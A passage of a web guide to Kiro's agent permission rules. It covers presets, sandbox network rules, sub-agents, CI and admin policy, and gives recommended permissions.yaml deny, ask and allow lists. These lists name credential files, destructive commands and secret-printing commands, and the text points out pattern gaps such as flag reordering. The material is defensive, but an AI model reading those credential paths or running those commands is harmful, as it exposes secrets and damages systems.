+ <p>You rarely need to type rules by hand. When Kiro asks for approval, <b>Always allow</b> and <b>Always deny</b> open a picker for the <b>pattern</b> and for where the rule is saved <a class="ref" href="#ref-1">[1]</a>.</p>
+ <div class="diag"><div class="bar"><b>From a prompt to a saved rule</b><button class="btn" data-copy="d3">Copy Mermaid</button></div>
+<div class="mm"><pre class="mermaid" id="d3">flowchart LR
+  P["Prompt:
+git stash pop"] --> C{"Your choice"}
+  C -- "Allow / Deny" --> O["This call only,
+nothing saved"]
+  C -- "Always allow /
+Always deny" --> T{"Pattern"}
+  T --> T1["git stash pop
+(exact)"]
+  T --> T2["git stash *
+(subcommand)"]
+  T --> T3["git *
+(base command)"]
+  T1 & T2 & T3 --> S{"Apply to"}
+  S --> S1["This session
+(memory)"]
+  S --> S2["This workspace
+~/.kiro/workspace-roots/…"]
+  S --> S3["All workspaces
+~/.kiro/settings/…"]</pre></div>
+ </div>
+ <p class="cap">Approval flow, pattern tiers and save locations from Kiro's Permissions page <a class="ref" href="#ref-1">[1]</a>. In the CLI V3 picker, press <code>s</code> to cycle between session, workspace and user; it starts at session <a class="ref" href="#ref-1">[1]</a>.</p>
+ <ul>
+  <li><b>Pick the narrowest tier.</b> Kiro's advice: "prefer the subcommand tier when you repeat one operation such as <code>git stash</code>, and the pattern tier when you trust a whole command" <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Wrappers get no broad tiers.</b> For a command that starts with <code>sudo</code>, <code>env</code> or an environment assignment, Kiro offers neither the subcommand nor the base-command tier <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Suggested file patterns can be broad.</b> Approving <code>.env.local</code> may suggest <code>.env*</code> or <code>**/.env*</code>. "You can edit the suggestion to be more restrictive or more permissive" <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>No Always buttons?</b> If Kiro "cannot verify a working saved rule, it hides <b>Always allow</b> and <b>Always deny</b> and explains why" <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Writes outside the workspace</b> can be granted as a whole folder with <b>Allow a folder</b>. Any eligible folder can be granted for the session; to save it, a folder inside the workspace can use workspace scope, and one outside can use user scope <a class="ref" href="#ref-1">[1]</a>.</li>
+ </ul>
+</div></section>
+
+<section class="band alt" id="presets"><div class="wrap">
+ <h2>Presets and Approve for me</h2>
+ <p>Presets are named rule sets. List one under <code>policies:</code> in a user or workspace file and "it is expanded at that file's scope and persists with the file" <a class="ref" href="#ref-1">[1]</a>. An ACP client, such as a CI harness, can also request presets for one session <a class="ref" href="#ref-1">[1]</a>.</p>
+ <table class="cmp">
+  <thead><tr><th>Preset</th><th>What it allows</th></tr></thead>
+  <tbody>
+   <tr><td><code>read-workspace</code></td><td data-h="Allows"><code>fs_read</code> within <code>./**</code> <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>edit-workspace</code></td><td data-h="Allows"><code>fs_read</code> and <code>fs_write</code> within <code>./**</code> <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>read-all</code></td><td data-h="Allows"><code>fs_read</code> anywhere, plus <code>web_fetch</code> and <code>web_search</code> <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>read-only-shell</code></td><td data-h="Allows">System info and read-only <code>git</code>, <code>cargo</code>, <code>npm</code>, <code>docker</code>, <code>kubectl</code> and <code>rustup</code> queries <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>dev-shell</code></td><td data-h="Allows"><code>read-only-shell</code> plus git writes, <code>cargo</code>, <code>npm</code>, <code>bun</code>, <code>yarn</code>, <code>mkdir</code>, <code>touch</code>, <code>mv</code>, <code>cp</code>, <code>ls</code>, <code>cat</code>, <code>grep</code>, <code>echo</code> <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>allow-all</code></td><td data-h="Allows">Every capability except <code>sandbox_network</code>. Kiro suggests it only "where the environment itself is the boundary" <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>approve-for-me</code></td><td data-h="Allows"><code>edit-workspace</code> and <code>read-only-shell</code>, plus an <code>evaluate</code> rule for every capability <a class="ref" href="#ref-1">[1]</a></td></tr>
+  </tbody>
+ </table>
+ <p class="cap">Presets from Kiro's Permissions page <a class="ref" href="#ref-1">[1]</a>. Every preset except <code>approve-for-me</code> contains only <code>allow</code> rules <a class="ref" href="#ref-1">[1]</a>.</p>
+ <div class="two">
+  <div class="card"><span class="tag">In the file</span><h3>What Approve for me writes</h3>
+   <p>In Kiro CLI 2.36 or later, choosing <b>approve for me</b> under <code>/permissions</code> → <b>Policies</b> adds this to the workspace file <a class="ref" href="#ref-1">[1]</a>:</p>
+   <div class="sh"><pre>policies:
+  - approve-for-me</pre><button>Copy</button></div>
+   <p>To verify, run <code>/permissions</code>, choose <b>Policies</b>, and check that <b>approve for me</b> is marked <code>[active]</code> <a class="ref" href="#ref-1">[1]</a>. Choosing <b>ask for approval</b> removes it from the workspace file. If it's in your user file, remove it there by hand <a class="ref" href="#ref-1">[1]</a>.</p></div>
+  <div class="card"><span class="tag">Limits</span><h3>What presets can't do</h3>
+   <ul>
+    <li>Your <code>deny</code> rules, admin rules and Kiro's invariants still win over any preset <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><code>evaluate</code> only handles actions "no deny, ask, or allow rule settles" <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li>Without the trust classifier, <code>approve-for-me</code> "contributes no rules and the session keeps asking" <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li>File operations outside the workspace aren't judged by Approve for me and keep their normal prompt <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li>An unknown preset ID in a client request rejects the session, with "no silent fallback" <a class="ref" href="#ref-1">[1]</a>.</li>
+   </ul></div>
+ </div>
+</div></section>
+
+<section class="band" id="sandbox-network"><div class="wrap">
+ <h2><code>sandbox_network</code>: the one rule where order matters</h2>
+ <p>When the local command sandbox is on, <code>sandbox_network</code> rules decide which hosts sandboxed commands can reach, on top of the sandbox's <code>networkAccess</code> mode <a class="ref" href="#ref-4">[4]</a>. Patterns are case-insensitive exact host names or <code>*.suffix</code>, and only <code>allow</code> and <code>deny</code> make sense here <a class="ref" href="#ref-4">[4]</a>.</p>
+ <div class="two">
+  <div class="sh" style="margin-top:0"><pre>rules:
+  - capability: sandbox_network
+    match: ['packages.internal.example.com']
+    effect: allow
+  # Keep this rule before the wildcard below.
+  - capability: sandbox_network
+    match: ['uploads.example-corp.net']
+    effect: deny
+  - capability: sandbox_network
+    match: ['*.example-corp.net']
+    effect: allow</pre><button>Copy</button></div>
+  <div class="card"><span class="tag">Why order matters here</span><h3>First-match host filters</h3>
+   <p>Kiro says to "keep specific <code>sandbox_network</code> denies before broader wildcard allows for compatibility with first-match host filters" <a class="ref" href="#ref-1">[1]</a>. For tool actions, deny-overrides still applies, so rule order doesn't matter there <a class="ref" href="#ref-1">[1]</a>.</p>
+   <p><code>sandbox_network</code> isn't part of <code>all</code>, so no preset or <code>all</code> rule opens the network <a class="ref" href="#ref-1">[1]</a> <a class="ref" href="#ref-4">[4]</a>. The example is from Kiro's sandbox page <a class="ref" href="#ref-4">[4]</a>.</p></div>
+ </div>
+</div></section>
+
+<section class="band alt" id="agents"><div class="wrap">
+ <h2>Agents and sub-agents</h2>
+ <p>An agent profile can carry its own rules in a <code>permissions</code> field. They use "the same syntax as <code>permissions.yaml</code> files" but in JSON, and apply only to that agent <a class="ref" href="#ref-5">[5]</a>. In CLI V3, this field replaces the 2.x <code>allowedTools</code> and <code>toolsSettings</code>, which V3 ignores <a class="ref" href="#ref-5">[5]</a> <a class="ref" href="#ref-6">[6]</a>.</p>
+ <div class="two">
+  <div class="sh" style="margin-top:0"><pre>{
+  "tools": ["read", "write", "shell", "subagent/data-analyst"],
+  "permissions": {
+    "rules": [
+      { "capability": "subagent", "match": ["data-analyst"], "effect": "allow" },
+      { "capability": "mcp", "match": ["analytics/*"], "effect": "allow" }
+    ]
+  }
+}</pre><button>Copy</button></div>
+  <div class="diag" style="margin-top:0"><div class="bar"><b>A sub-agent's tool call</b><button class="btn" data-copy="d4">Copy Mermaid</button></div>
+<div class="mm"><pre class="mermaid" id="d4">flowchart TD
+  A["Sub-agent wants a tool"] --> B{"Deny in parent
+or sub-agent?"}
+  B -- "Yes" --> X["Denied"]
+  B -- "No" --> C{"Ask in either?"}
+  C -- "Yes" --> Q["Prompt"]
+  C -- "No" --> D{"Parent session
+allows it?"}
+  D -- "Yes" --> OK["Runs"]
+  D -- "No rule" --> Q</pre></div>
+  </div>
+ </div>
+ <p class="cap">Example and rules from Kiro's Sub-agents page <a class="ref" href="#ref-6">[6]</a>. The parent agent needs the <code>mcp</code> rule even though it doesn't use the <code>analytics</code> server itself <a class="ref" href="#ref-6">[6]</a>. A sub-agent's <code>allow</code> rules count on their own only when it runs as the top-level agent, e.g. <code>kiro-cli chat --agent &lt;name&gt;</code> <a class="ref" href="#ref-6">[6]</a>.</p>
+ <p>A <code>subagent</code> <code>allow</code> only skips the prompt to <em>start</em> the sub-agent. "It doesn't approve the sub-agent's tool calls" <a class="ref" href="#ref-6">[6]</a>. To approve those calls, put the same rules in the parent agent, your user file or your workspace file <a class="ref" href="#ref-6">[6]</a>.</p>
+</div></section>
+
+<section class="band" id="ci-headless"><div class="wrap">
+ <h2>CI and headless runs</h2>
+ <p>"When no interactive client is available, every <code>ask</code> is treated as a deny" <a class="ref" href="#ref-1">[1]</a>. A headless session can do only what is explicitly allowed, so in CI your <code>allow</code> rules are the whole grant <a class="ref" href="#ref-1">[1]</a>.</p>
+ <div class="two">
+  <div class="card"><span class="tag">Kiro's suggestion</span><h3>Allow everything, in a throwaway box</h3>
+   <p>Kiro's CI example is a user file in the CI environment <a class="ref" href="#ref-1">[1]</a> <a class="ref" href="#ref-2">[2]</a>:</p>
+   <div class="sh"><pre># ~/.kiro/settings/permissions.yaml (CI environment)
+rules:
+  - capability: all
+    effect: allow</pre><button>Copy</button></div>
+   <p>That's the same grant as the <code>allow-all</code> preset, which Kiro limits to a "container that is discarded after the run" <a class="ref" href="#ref-1">[1]</a>. Add <code>deny</code> rules for anything the pipeline must never touch; Kiro suggests that for CI harnesses too <a class="ref" href="#ref-1">[1]</a>.</p></div>
+  <div class="card"><span class="tag rec">Narrower</span><h3>Allow only what the job needs</h3>
+   <div class="sh"><pre># ~/.kiro/settings/permissions.yaml (CI environment)
+policies:
+  - edit-workspace
+  - dev-shell
+rules:
+  - capability: shell
+    match: ["git push*", "npm publish*"]
+    effect: deny
+  - capability: web_fetch
+    effect: deny</pre><button>Copy</button></div>
+   <p>Kiro's "autonomous build-and-test loop" profile is <code>edit-workspace</code> + <code>dev-shell</code> <a class="ref" href="#ref-1">[1]</a>. Whether every preset ID works under <code>policies:</code> in a file, and not only <code>approve-for-me</code>, isn't shown in the docs. <strong>Unverified.</strong> They say "a preset named under <code>policies:</code>" is expanded at that file's scope <a class="ref" href="#ref-1">[1]</a>.</p></div>
+ </div>
+ <p><b>Session flags instead of a file:</b> <code>--trust-all-tools</code> trusts every tool for one session, and <code>deny</code> rules still apply <a class="ref" href="#ref-2">[2]</a>. In V3, <code>--trust-tools=read_file,grep_search</code> pre-approves exact tool IDs, but only with <code>--no-interactive</code> <a class="ref" href="#ref-2">[2]</a>. Kiro's headless guide prefers it over <code>--trust-all-tools</code>, and a call that would need a prompt fails with <code>[denied] tool permission approval is not supported in non-interactive mode. Use --trust-all-tools to auto-approve.</code> <a class="ref" href="#ref-7">[7]</a> A headless run also denies sub-agent tool calls the parent's policy doesn't allow <a class="ref" href="#ref-1">[1]</a>.</p>
+</div></section>
+
+<section class="band alt" id="organization-policy"><div class="wrap">
+ <h2>Organization policy</h2>
+ <p>Admins have two ways to add rules above everyone's <code>permissions.yaml</code>. They behave differently.</p>
+ <div class="two">
+  <div class="card"><span class="tag">On the machine</span><h3><code>managed-settings.json</code></h3>
+   <p>A JSON file at an admin-only path, read by both the IDE and the CLI. A restart applies it <a class="ref" href="#ref-8">[8]</a>:</p>
+   <ul>
+    <li>macOS: <code>/Library/Application Support/Kiro/managed-settings.json</code></li>
+    <li>Windows: <code>C:\ProgramData\Kiro\managed-settings.json</code></li>
+    <li>Linux: <code>/etc/kiro/managed-settings.json</code></li>
+   </ul>
+   <div class="sh"><pre>{
+  "rules": [
+    { "capability": "web_fetch", "effect": "deny" },
+    { "capability": "shell", "match": ["rm *", "sudo *"], "effect": "deny" }
+  ]
+}</pre><button>Copy</button></div>
+   <p>Only <code>deny</code> and <code>ask</code> are allowed. A rule with <code>allow</code> or an unknown field rejects the whole file, and Kiro then denies every tool call. Unknown capabilities are skipped with a warning <a class="ref" href="#ref-8">[8]</a>.</p></div>
+  <div class="card"><span class="tag">From the service</span><h3>Enterprise Management (KGL)</h3>
+   <p>Rules written in Kiro Governance Language in the AWS console. They follow different rules from <code>permissions.yaml</code> <a class="ref" href="#ref-9">[9]</a>:</p>
+   <ul>
+    <li>KGL rules <em>can</em> <code>allow</code> <a class="ref" href="#ref-9">[9]</a>.</li>
+    <li>"Adding any rule" for <code>fs_read</code>, <code>fs_write</code>, <code>shell</code>, <code>web_search</code>, <code>web_fetch</code> or <code>mcp</code> "turns on default deny for everyone on the profile", even a <code>deny</code>, or a rule whose <code>when</code> doesn't match the user <a class="ref" href="#ref-9">[9]</a>.</li>
+    <li>An <code>fs_read</code> <code>allow</code> with no <code>match</code> can open protected credential files such as <code>~/.ssh/**</code> to sandboxed commands <a class="ref" href="#ref-9">[9]</a>.</li>
+   </ul>
+   <p>Both kinds are "enforced at the client level" and "can be circumvented" by someone with admin access to the machine <a class="ref" href="#ref-8">[8]</a>.</p></div>
+ </div>
+ <p>When an admin rule blocks a call, Kiro reports the rule source as "administration" and says the user's own settings can't override it <a class="ref" href="#ref-8">[8]</a>.</p>
+</div></section>
+
+<section class="band" id="recommended-set"><div class="wrap">
+ <h2>Recommended sets: software engineers and IT administrators</h2>
+ <p>These two sets are <strong>our recommendation, not Kiro's</strong>. They use only rule forms shown in Kiro's docs, and each choice cites the behavior it relies on. None of it was run in Kiro <a class="ref" href="#ref-11">[11]</a>. Both follow one pattern: <code>deny</code> what's never worth a prompt, <code>ask</code> before anything hard to undo, and <code>allow</code> the routine work. Start from the one closer to your job: <a href="#set-swe">software engineers</a> or <a href="#set-it">IT administrators</a>.</p>
+ <h3 id="set-swe">For software engineers</h3>
+ <p>The idea is to split the work between the two files: the <b>user file</b> holds guardrails for every project, and each <b>workspace file</b> removes prompts for one project's routine work. Because <code>ask</code> and <code>deny</code> beat <code>allow</code> across scopes, nothing a workspace file allows can loosen the user file's guardrails <a class="ref" href="#ref-1">[1]</a>.</p>
+ <figure class="feat">
+  <svg viewBox="0 0 760 250" role="img" aria-label="The recommended set in three layers. User file, every project: deny secrets and credential stores, deny sudo and force-push, ask before rm, git push, git reset --hard, git clean and package publishing. Workspace file, one project: allow the project's test, lint and build commands, everyday git commands and writes to source and test folders; ask before changing CI config and dependency manifests. Kiro defaults underneath: workspace reads and read-only git allowed, everything else prompts. Because ask and deny beat allow in every scope, a workspace allow never removes a user-file ask or deny.">
+   <g font-family="Inter" font-size="12.5">
+    <rect x="0" y="0" width="760" height="76" rx="12" fill="#10223a"/>
+    <text x="16" y="26" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="15">User file: guardrails for every project</text>
+    <text x="16" y="48" fill="#e6eef7">deny: secrets, credential stores, sudo, force-push</text>
+    <text x="16" y="66" fill="#e6eef7">ask: rm, git push, git reset --hard, git clean, publishing packages</text>
+    <rect x="0" y="88" width="760" height="76" rx="12" fill="#e3f3fc" stroke="#10223a"/>
+    <text x="16" y="114" fill="#10223a" font-family="Outfit" font-weight="700" font-size="15">Workspace file: one project's routine work</text>
+    <text x="16" y="136" fill="#10223a">allow: test, lint and build commands, everyday git, writes to src/ and tests/</text>
+    <text x="16" y="154" fill="#10223a">ask: CI config and dependency manifests</text>
+    <rect x="0" y="176" width="760" height="56" rx="12" fill="#ff7a1a"/>
+    <text x="16" y="200" fill="#10223a" font-family="Outfit" font-weight="700" font-size="15">Kiro defaults underneath</text>
+    <text x="16" y="220" fill="#10223a">workspace reads and read-only git run silently; everything else prompts</text>
+   </g>
+  </svg>
+  <figcaption class="cap">Our layering, built on the deny-overrides rule and the defaults on Kiro's Permissions page <a class="ref" href="#ref-1">[1]</a>.</figcaption>
+ </figure>
+ <div class="two">
+  <div class="card"><span class="tag rec">User file</span><h3><code>~/.kiro/settings/permissions.yaml</code></h3>
+   <div class="sh"><pre>rules:
+  # Secrets and credential stores: never read or write
+  - capability: filesystem
+    effect: deny
+    match:
+      - "**/.env"
+      - "**/.env.*"
+      - "**/*.pem"
+      - "**/*.key"
+      - "~/.ssh/**"
+      - "~/.aws/**"
+      - "~/.gnupg/**"
+      - "~/.npmrc"
+      - "~/.netrc"
+      - "~/.git-credentials"
+    exclude:
+      - "**/.env.example"
+
+  # Never: privilege escalation, history rewrites on remotes
+  - capability: shell
+    effect: deny
+    match:
+      - "sudo *"
+      - "git push --force*"
+      - "git push -f*"
+
+  # Always confirm: deletes, pushes, destructive git, publishing
+  - capability: shell
+    effect: ask
+    match:
+      - "rm *"
+      - "git push*"
+      - "git reset --hard*"
+      - "git clean*"
+      - "npm publish*"
+      - "uv publish*"</pre><button>Copy</button></div></div>
+  <div class="card"><span class="tag">Why each block</span><h3>The reasoning, rule by rule</h3>
+   <ul>
+    <li><b>Credential paths:</b> the list follows the credential stores Kiro's sandbox protects by default <a class="ref" href="#ref-9">[9]</a>. That protection covers sandboxed commands only <a class="ref" href="#ref-9">[9]</a>, so the <code>filesystem</code> deny extends it to Kiro's file tools <a class="ref" href="#ref-1">[1]</a>. The <code>exclude</code> keeps the harmless <code>.env.example</code> readable.</li>
+    <li><b><code>deny</code> for things never worth a prompt.</b> A <code>deny</code> blocks with no prompt, from any scope <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><b><code>ask</code> for things you sometimes want.</b> An <code>ask</code> rule "prompts every time and does not offer a persistent <b>Always</b> allow" <a class="ref" href="#ref-1">[1]</a>, so a habit of clicking <b>Always</b> can't wear it away.</li>
+    <li><b><code>"rm *"</code> as <code>ask</code>, not <code>"rm -rf *"</code> as <code>deny</code>.</b> It catches every flag order, which text patterns otherwise miss (see <a href="#patterns">Match patterns</a>), and it still lets you approve an ordinary delete.</li>
+    <li><b>Force-push</b> is denied in both spellings because patterns can't read flags. <code>git push origin main --force</code> misses the <code>deny</code> and only gets the <code>git push*</code> prompt, so add a hook if a hard block matters (see <a href="../securing-kiro-with-hooks/">part 7</a>).</li>
+   </ul></div>
+ </div>
+ <div class="two">
+  <div class="card"><span class="tag rec">Workspace file</span><h3>One project (Node example)</h3>
+   <p>Create it from a prompt with <b>Always allow → This workspace</b>, then replace its contents. See <a href="#where-files-live">Where the files live</a>.</p>
+   <div class="sh"><pre>rules:
+  # This project's routine commands
+  - capability: shell
+    effect: allow
+    match:
+      - "npm test*"
+      - "npm run lint*"
+      - "npm run build*"
+      - "npx tsc*"
+      - "git add *"
+      - "git commit *"
+      - "git switch *"
+      - "git checkout -b *"
+      - "git stash*"
+
+  # Edits where code and tests live
+  - capability: fs_write
+    effect: allow
+    match: ["src/**", "tests/**"]
+
+  # Confirm changes to CI and dependencies
+  - capability: fs_write
+    effect: ask
+    match:
+      - ".github/**"
+      - "package.json"
+      - "package-lock.json"</pre><button>Copy</button></div>
+   <p>For a Python project, use <code>"uv run pytest*"</code>, <code>"uv run ruff*"</code>, and ask on <code>pyproject.toml</code> and <code>uv.lock</code>.</p></div>
+  <div class="card"><span class="tag">Why each block</span><h3>What this file does and doesn't do</h3>
+   <ul>
+    <li><b>Name commands, not tools.</b> <code>"npm test*"</code> rather than <code>"npm *"</code> keeps <code>npm install</code> and <code>npm exec</code> prompting. Shell patterns are plain text globs <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><b>An allowed test command still runs the project's own scripts.</b> A rule sees the command line, not what the script does afterward. Turn on the <a href="https://kiro.dev/docs/sandbox/">local command sandbox</a> to limit what those scripts can reach <a class="ref" href="#ref-4">[4]</a>.</li>
+    <li><b><code>git push</code> still asks.</b> The user file's <code>ask</code> beats any workspace <code>allow</code> <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><b>Writes elsewhere still prompt,</b> including new top-level files, because no rule allows them <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><b>Kiro's own always-ask paths stay.</b> Writes to <code>.git/**</code> and <code>.kiro/hooks</code> ask no matter what this file allows <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><b>MCP and the web keep prompting.</b> Add <code>mcp</code> allows per server as you come to trust them, e.g. <code>match: ["github/*"]</code> with an <code>exclude</code> for write tools <a class="ref" href="#ref-1">[1]</a>.</li>
+   </ul></div>
+ </div>
+ <h3>How common requests come out</h3>
+ <table class="cmp">
+  <thead><tr><th>Agent wants to</th><th>Result</th><th>Because</th></tr></thead>
+  <tbody>
+   <tr><td><code>npm test</code></td><td data-h="Result">Runs</td><td data-h="Because">Workspace <code>allow</code></td></tr>
+   <tr><td>Edit <code>src/app.ts</code></td><td data-h="Result">Runs</td><td data-h="Because">Workspace <code>allow</code> on <code>src/**</code></td></tr>
+   <tr><td>Edit <code>package.json</code></td><td data-h="Result">Prompts</td><td data-h="Because">Workspace <code>ask</code></td></tr>
+   <tr><td><code>git commit -m "fix" &amp;&amp; git push</code></td><td data-h="Result">Prompts for the push</td><td data-h="Because">Split into two commands <a class="ref" href="#ref-1">[1]</a>; user <code>ask</code> on <code>git push*</code></td></tr>
+   <tr><td><code>git push -f origin main</code></td><td data-h="Result">Blocked</td><td data-h="Because">User <code>deny</code></td></tr>
+   <tr><td>Read <code>.env</code></td><td data-h="Result">Blocked</td><td data-h="Because">User <code>deny</code> on <code>filesystem</code></td></tr>
+   <tr><td><code>rm -fr dist</code></td><td data-h="Result">Prompts</td><td data-h="Because">User <code>ask</code> on <code>"rm *"</code></td></tr>
+   <tr><td><code>npm install left-pad</code></td><td data-h="Result">Prompts</td><td data-h="Because">No rule; default <a class="ref" href="#ref-1">[1]</a></td></tr>
+  </tbody>
+ </table>
+ <p class="cap">Outcomes worked from Kiro's documented rules; not run in Kiro <a class="ref" href="#ref-11">[11]</a>.</p>
+ <h3 id="set-it">For IT administrators</h3>
+ <p>IT work carries different risks. The dangerous commands change live systems (<code>kubectl</code>, <code>terraform</code>, cloud CLIs, <code>ssh</code>, services) rather than a repository you can roll back, and much of it runs in PowerShell. Kiro's <code>shell</code> capability covers PowerShell (<code>execute_pwsh</code>) as well as bash <a class="ref" href="#ref-10">[10]</a>, and it parses both <a class="ref" href="#ref-1">[1]</a>. So the plan is to <b>allow looking, ask before changing, and deny the few commands that are never worth it</b>. Because admins often work outside any one project, this set lives in the user file.</p>
+ <figure class="feat">
+  <svg viewBox="0 0 760 200" role="img" aria-label="The IT administrator set in three columns. Allow silently: read-only queries such as kubectl get, describe and logs, terraform plan and validate, aws describe, list and get, and PowerShell Get commands, minus anything that returns secrets. Ask every time: changes to live systems such as kubectl apply, delete, edit and scale, terraform apply, aws delete and terminate, ssh and scp, service restarts, and Remove-Item. Deny: sudo, terraform destroy, Set-ExecutionPolicy, and reads of credential files.">
+   <g font-family="Inter" font-size="12.5">
+    <rect x="0" y="0" width="246" height="200" rx="12" fill="#e3f3fc" stroke="#10223a"/>
+    <text x="14" y="28" fill="#10223a" font-family="Outfit" font-weight="700" font-size="15">Allow: look</text>
+    <g fill="#10223a"><text x="14" y="58">kubectl get / describe / logs</text><text x="14" y="80">terraform plan / validate</text><text x="14" y="102">aws … describe- / list- / get-</text><text x="14" y="124">PowerShell Get-*</text><text x="14" y="158" font-weight="600">minus anything that</text><text x="14" y="176" font-weight="600">returns secrets</text></g>
+    <rect x="257" y="0" width="246" height="200" rx="12" fill="#ff7a1a"/>
+    <text x="271" y="28" fill="#10223a" font-family="Outfit" font-weight="700" font-size="15">Ask: change</text>
+    <g fill="#10223a"><text x="271" y="58">kubectl apply / delete / edit</text><text x="271" y="80">terraform apply</text><text x="271" y="102">aws … delete- / terminate-</text><text x="271" y="124">ssh, scp</text><text x="271" y="146">systemctl, Restart-Service</text><text x="271" y="168">Remove-Item, rm</text></g>
+    <rect x="514" y="0" width="246" height="200" rx="12" fill="#10223a"/>
+    <text x="528" y="28" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="15">Deny: never</text>
+    <g fill="#e6eef7"><text x="528" y="58">sudo</text><text x="528" y="80">terraform destroy</text><text x="528" y="102">Set-ExecutionPolicy</text><text x="528" y="124">credential files via</text><text x="528" y="142">Kiro's file tools</text></g>
+   </g>
+  </svg>
+  <figcaption class="cap">Our grouping; rule behavior from Kiro's Permissions page <a class="ref" href="#ref-1">[1]</a>.</figcaption>
+ </figure>
+ <div class="two">
+  <div class="card"><span class="tag rec">User file</span><h3><code>~/.kiro/settings/permissions.yaml</code></h3>
+   <div class="sh"><pre>rules:
+  # Credentials: never through Kiro's file tools
+  - capability: filesystem
+    effect: deny
+    match:
+      - "**/.env"
+      - "**/*.pem"
+      - "**/*.key"
+      - "**/*.pfx"
+      - "~/.ssh/**"
+      - "~/.aws/**"
+      - "~/.kube/**"
+      - "~/.azure/**"
+      - "~/.config/gcloud/**"
+
+  # Never
+  - capability: shell
+    effect: deny
+    match:
+      - "sudo *"
+      - "terraform destroy*"
+      - "Set-ExecutionPolicy*"
+
+  # Ask every time: anything that changes a live system
+  - capability: shell
+    effect: ask
+    match:
+      - "kubectl apply*"
+      - "kubectl delete*"
+      - "kubectl edit*"
+      - "kubectl scale*"
+      - "kubectl rollout*"
+      - "terraform apply*"
+      - "aws * delete-*"
+      - "aws * terminate-*"
+      - "ssh *"
+      - "scp *"
+      - "systemctl *"
+      - "Restart-Service*"
+      - "Stop-Service*"
+      - "Remove-Item*"
+      - "rm *"
+
+  # Allow looking, minus commands that print secrets
+  - capability: shell
+    effect: allow
+    match:
+      - "kubectl get *"
+      - "kubectl describe *"
+      - "kubectl logs *"
+      - "terraform plan*"
+      - "terraform validate*"
+      - "aws * describe-*"
+      - "aws * list-*"
+      - "aws * get-*"
+      - "Get-*"
+    exclude:
+      - "kubectl get secret*"
+      - "aws secretsmanager *"
+      - "aws ssm get-parameter*"
+      - "Get-Content*"
+      - "Get-Credential*"</pre><button>Copy</button></div></div>
+  <div class="card"><span class="tag">Why each block</span><h3>The reasoning, rule by rule</h3>
+   <ul>
+    <li><b>Middle wildcards work.</b> Shell patterns use <code>*</code> for "any sequence of characters" <a class="ref" href="#ref-1">[1]</a>, so <code>"aws * delete-*"</code> covers <code>aws s3api delete-object …</code> and <code>aws ec2 delete-volume …</code> in one rule.</li>
+    <li><b>Broad read allows leak secrets.</b> <code>aws * get-*</code> would also match <code>aws secretsmanager get-secret-value</code>, and <code>Get-*</code> matches <code>Get-Content</code>, which can print any file. The <code>exclude</code> list removes those, so they fall back to a prompt <a class="ref" href="#ref-1">[1]</a>. Review this list for the tools you actually use.</li>
+    <li><b>A file-tool deny may not stop a shell read.</b> Kiro's docs say sandboxed commands follow your file rules <a class="ref" href="#ref-4">[4]</a>, but don't say the same for unsandboxed commands. We assume <code>Get-Content ~/.aws/credentials</code> outside the sandbox isn't covered by the <code>filesystem</code> deny. That's why <code>Get-Content</code> is excluded, and why the sandbox matters. <strong>Unverified.</strong></li>
+    <li><b><code>ask</code>, not <code>allow</code>, for changes.</b> An <code>ask</code> "prompts every time and does not offer a persistent <b>Always</b> allow" <a class="ref" href="#ref-1">[1]</a>, so production changes always get a human look.</li>
+    <li><b>Kiro already reads flags.</b> Its parser checks combined short flags and treats options that launch other programs as not read-only <a class="ref" href="#ref-1">[1]</a>. Patterns still match text, though, so <code>terraform -chdir=infra apply</code> misses <code>"terraform apply*"</code> and only gets the default prompt.</li>
+    <li><b>Case:</b> PowerShell ignores case, but the docs don't say whether Kiro's shell patterns do. Only <code>sandbox_network</code> patterns are documented as case-insensitive <a class="ref" href="#ref-4">[4]</a>. <strong>Unverified.</strong> Write the cmdlet names in their usual case.</li>
+   </ul></div>
+ </div>
+ <p><b>With the sandbox on,</b> cloud and cluster commands need network access. Under the default <code>DEFAULT_BLOCKED</code> mode, add <code>sandbox_network</code> allows for your API hosts, for example <code>'*.amazonaws.com'</code> or your cluster's API server <a class="ref" href="#ref-4">[4]</a>. The docs don't list which hosts <code>COMMON_DEPENDENCIES</code> includes, so don't rely on it for cloud APIs. <strong>Unverified.</strong></p>
+ <h3>How common requests come out</h3>
+ <table class="cmp">
+  <thead><tr><th>Agent wants to</th><th>Result</th><th>Because</th></tr></thead>
+  <tbody>
+   <tr><td><code>kubectl get pods -n web</code></td><td data-h="Result">Runs</td><td data-h="Because"><code>allow</code></td></tr>
+   <tr><td><code>kubectl get secret db -o yaml</code></td><td data-h="Result">Prompts</td><td data-h="Because">Excluded from the <code>allow</code>; no other rule</td></tr>
+   <tr><td><code>kubectl delete pod web-1</code></td><td data-h="Result">Prompts, every time</td><td data-h="Because"><code>ask</code></td></tr>
+   <tr><td><code>terraform plan</code></td><td data-h="Result">Runs</td><td data-h="Because"><code>allow</code></td></tr>
+   <tr><td><code>terraform destroy</code></td><td data-h="Result">Blocked</td><td data-h="Because"><code>deny</code></td></tr>
+   <tr><td><code>aws ec2 describe-instances</code></td><td data-h="Result">Runs</td><td data-h="Because"><code>allow</code> on <code>"aws * describe-*"</code></td></tr>
+   <tr><td><code>Get-Service | Restart-Service</code></td><td data-h="Result">Prompts for the restart</td><td data-h="Because">Split at the pipe <a class="ref" href="#ref-1">[1]</a>; <code>ask</code> on <code>Restart-Service*</code></td></tr>
